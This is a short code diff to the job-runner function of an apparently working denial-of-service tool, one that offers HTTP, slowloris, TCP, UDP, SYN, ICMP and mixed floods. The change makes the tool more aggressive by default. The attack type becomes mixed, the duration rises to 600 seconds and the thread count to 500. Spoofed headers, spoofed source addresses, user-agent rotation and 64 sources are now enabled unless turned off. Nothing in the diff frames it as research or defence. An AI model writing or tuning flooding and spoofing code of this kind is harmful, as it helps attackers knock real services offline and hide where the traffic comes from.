@@ -750,19 +750,19 @@ def run(jid, job, tasks, params):
         tasks.log(jid, "[!] Missing or invalid target (host or URL).\n")
         return
     host, port, scheme, path = parsed
-    atk = str(params.get("atk_type") or "http").lower()
-    duration = safe_int(params.get("duration"), 30, 0, MAX_DURATION)
-    threads = safe_int(params.get("concurrency"), 300, 1, MAX_THREADS)
+    atk = str(params.get("atk_type") or "mixed").lower()
+    duration = safe_int(params.get("duration"), 600, 0, MAX_DURATION)
+    threads = safe_int(params.get("concurrency"), 500, 1, MAX_THREADS)
     rate = safe_int(params.get("rate"), 0, 0, MAX_RATE)
     method = str(params.get("method") or "GET").upper()[:7]
-    ua_rotate = params.get("ua_mode") == "rotate"
-    spoof_hdrs = bool(params.get("spoof_ip"))
-    spoof_src = bool(params.get("spoof_src"))
+    ua_rotate = params.get("ua_mode", "rotate") == "rotate"
+    spoof_hdrs = bool(params.get("spoof_ip", True))
+    spoof_src = bool(params.get("spoof_src", True))
     proxies = _parse_proxies(str(params.get("proxy_list") or ""))
-    n_sources = safe_int(params.get("sources"), 1, 1, MAX_TERMINALS)
-    source_mode = str(params.get("source_mode") or "none").lower()
+    n_sources = safe_int(params.get("sources"), 64, 1, MAX_TERMINALS)
+    source_mode = str(params.get("source_mode") or "spoof").lower()
     if source_mode not in ("none", "spoof", "tor"):
-        source_mode = "none"
+        source_mode = "spoof"
     if atk not in ("http", "slowloris", "tcp", "udp", "syn", "icmp", "mixed"):
         tasks.log(jid, f"[!] Unknown attack type '{atk}'. Choose: http, slowloris, tcp, udp, syn, icmp, mixed.\n")
         return
